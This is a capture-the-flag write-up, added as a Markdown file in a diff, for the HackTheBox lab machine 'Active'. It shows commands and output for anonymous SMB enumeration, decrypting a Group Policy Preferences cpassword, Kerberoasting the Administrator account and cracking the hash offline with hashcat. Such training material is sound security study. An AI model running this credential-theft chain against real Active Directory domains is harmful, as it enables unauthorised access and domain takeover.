@@ -1,0 +1,251 @@
+---
+title: "Active"
+description: "HackTheBox Active: anonymous SMB exposes a GPP Groups.xml cpassword for SVC_TGS, and Kerberoasting the Administrator SPN cracks to the domain password."
+date: "2026-12-28"
+difficulty: "Easy"
+published: true
+---
+
+# Active
+
+[Machine link](https://app.hackthebox.com/machines/Active)
+
+---
+
+## Machine Information
+
+| | |
+|---|---|
+| **Name** | Active |
+| **Platform** | Hack The Box |
+| **Difficulty** | Easy |
+| **OS** | Windows (Server 2008 R2) |
+| **Release** | 2018-07-28, retired 2024-05-04 |
+| **Target** | 10.129.8.146 |
+| **Domain** | active.htb |
+| **Attack vector** | Anonymous SMB enumeration, GPP `cpassword` decryption, Kerberoasting |
+
+## Summary
+
+Active is an easy Windows machine featuring two classic Active Directory misconfigurations. Anonymous SMB access to the `Replication` share exposes a Group Policy Preferences `Groups.xml` file containing an AES-encrypted `cpassword` for `SVC_TGS`. Decrypting it with `gpp-decrypt` grants authenticated SMB access to read `user.txt`, and Kerberoasting the `Administrator` SPN (`active/CIFS:445`) via `GetUserSPNs.py` yields a TGS hash that cracks offline with `hashcat` to reveal the `Administrator` password.
+
+---
+
+## Enumeration
+
+### Nmap Scan
+
+```bash
+nmap -sC -sV 10.129.8.146
+```
+
+```text
+PORT      STATE SERVICE       VERSION
+53/tcp    open  domain        Microsoft DNS 6.1.7601 (Windows Server 2008 R2 SP1)
+88/tcp    open  kerberos-sec  Microsoft Windows Kerberos
+135/tcp   open  msrpc         Microsoft Windows RPC
+139/tcp   open  netbios-ssn   Microsoft Windows netbios-ssn
+389/tcp   open  ldap          Microsoft Windows Active Directory LDAP (Domain: active.htb)
+445/tcp   open  microsoft-ds?
+464/tcp   open  kpasswd5?
+3268/tcp  open  ldap          Microsoft Windows Active Directory LDAP
+49152/tcp open  msrpc         Microsoft Windows RPC
+Service Info: Host: DC; OS: Windows
+```
+
+### Task 1
+
+**How many SMB shares are shared by the target?**
+
+```bash
+echo "10.129.8.146 active.htb" | sudo tee -a /etc/hosts
+smbclient -N -L //10.129.8.146
+```
+
+```text
+Anonymous login successful
+
+        Sharename       Type      Comment
+        ADMIN$          Disk      Remote Admin
+        C$              Disk      Default share
+        IPC$            IPC       Remote IPC
+        NETLOGON        Disk      Logon server share
+        Replication     Disk
+        SYSVOL          Disk      Logon server share
+        Users           Disk
+```
+
+**Answer:** `7`
+
+### Task 2
+
+**What is the name of the share that allows anonymous read access?**
+
+```bash
+smbmap -H 10.129.8.146
+```
+
+```text
+        Disk                                                    Permissions     Comment
+        ADMIN$                                                  NO ACCESS       Remote Admin
+        C$                                                      NO ACCESS       Default share
+        IPC$                                                    NO ACCESS       Remote IPC
+        NETLOGON                                                NO ACCESS       Logon server share
+        Replication                                             READ ONLY
+        SYSVOL                                                  NO ACCESS       Logon server share
+        Users                                                   NO ACCESS
+```
+
+**Answer:** `Replication`
+
+### Task 3
+
+**Which file has encrypted account credentials in it?**
+
+Walk the policy tree inside `Replication` with `smbclient` and download the only credential file:
+
+```text
+active.htb/Policies/{31B2F340-016D-11D2-945F-00C04FB984F9}/MACHINE/Preferences/Groups/Groups.xml
+```
+
+```bash
+cat Groups.xml
+```
+
+```xml
+<Groups clsid="{3125E937-EB16-4b4c-9934-544FC6D24D26}"><User name="active.htb\SVC_TGS"><Properties cpassword="edBSHOwhZLTjt/QS9FeIcJ83mjWA98gw9guKOhJOdcqh+ZGMeXOsQbCpZ3xUjTLfCuNH8pG5aSVYdYw/NglVmQ" userName="active.htb\SVC_TGS"/></User>
+</Groups>
+```
+
+**Answer:** `Groups.xml`
+
+### Task 4
+
+**What is the decrypted password for the SVC_TGS account?**
+
+Download `gpp-decrypt`, install it in a virtual environment and decrypt the file:
+
+```bash
+git clone https://github.com/t0thkr1s/gpp-decrypt.git
+cd gpp-decrypt
+python3 -m venv myenv
+source myenv/bin/activate
+pip install gpp-decrypt
+python3 gpp-decrypt.py -f ~/Downloads/Groups.xml
+```
+
+```text
+[ * ] Username: active.htb\SVC_TGS
+[ * ] Password: GPPs…2k18
+```
+
+**Answer:** `GPPs…2k18`
+
+### Task 5: User Flag
+
+Authenticate to SMB with the decrypted password and check the shares:
+
+```bash
+nxc smb active.htb -u svc_tgs -p 'GPPs…2k18' --shares
+```
+
+`Users`, `SYSVOL`, `NETLOGON` and `Replication` are now readable. Download the user flag through `smbclient`:
+
+```bash
+smbclient //active.htb/Users -U 'active.htb/svc_tgs'
+```
+
+```text
+smb: \> cd SVC_TGS\
+smb: \SVC_TGS\> cd Desktop
+smb: \SVC_TGS\Desktop\> get user.txt
+getting file \SVC_TGS\Desktop\user.txt of size 34 as user.txt
+```
+
+```bash
+cat user.txt
+```
+
+```text
+9cbc…7169
+```
+
+### Task 6
+
+**Which service account on Active is vulnerable to Kerberoasting?**
+
+```bash
+GetUserSPNs.py active.htb/svc_tgs
+```
+
+```text
+ServicePrincipalName  Name           MemberOf
+active/CIFS:445       Administrator  CN=Group Policy Creator Owners,CN=Users,DC=active,DC=htb
+```
+
+**Answer:** `Administrator`
+
+### Task 7
+
+**What is the plaintext password for the administrator account?**
+
+Request a TGS for the Administrator SPN and save the hash:
+
+```bash
+GetUserSPNs.py active.htb/svc_tgs -request -outputfile administrator.hash
+```
+
+```text
+$krb5tgs$23$*Administrator$ACTIVE.HTB$active.htb/Administrator*$cad6053b...[truncated]
+```
+
+The example hashes show mode `13100` for Kerberos 5 TGS-REP. Crack it offline:
+
+```bash
+hashcat -m 13100 -a 0 administrator.hash /usr/share/wordlists/rockyou.txt
+```
+
+```text
+...:Tick…1968
+```
+
+**Answer:** `Tick…1968`
+
+---
+
+## Root Flag
+
+Use the cracked Administrator credentials to read the root flag from the `Users` share:
+
+```bash
+smbclient //active.htb/Users -U 'active.htb/Administrator'
+```
+
+```text
+smb: \> cd Administrator\Desktop\
+smb: \Administrator\Desktop\> get root.txt
+getting file \Administrator\Desktop\root.txt of size 34 as root.txt
+```
+
+```bash
+cat root.txt
+```
+
+```text
+eec0…2580
+```
+
+<div className="max-w-[420px] mx-auto">
+
+![You have solved Active](/images/writeups/hackthebox/active-solved.png)
+
+</div>
+
+---
+
+## Lessons Learned
+
+- **Anonymous share enumeration is a foothold.** An unauthenticated SMB listing named seven shares and identified `Replication` as the only readable one.
+- **Group Policy Preferences passwords are decryptable.** The `cpassword` attribute in `Groups.xml` used a published AES key, so `gpp-decrypt` recovered the SVC_TGS password without any cracking.
+- **A service account password unlocks the user flag.** The decrypted password gave authenticated SMB reads, including the `Users` share holding `user.txt`.
+- **SPNs on privileged accounts invite Kerberoasting.** The Administrator account had an SPN (`active/CIFS:445`), so any authenticated user could request a TGS and crack it offline with hashcat mode `13100`.
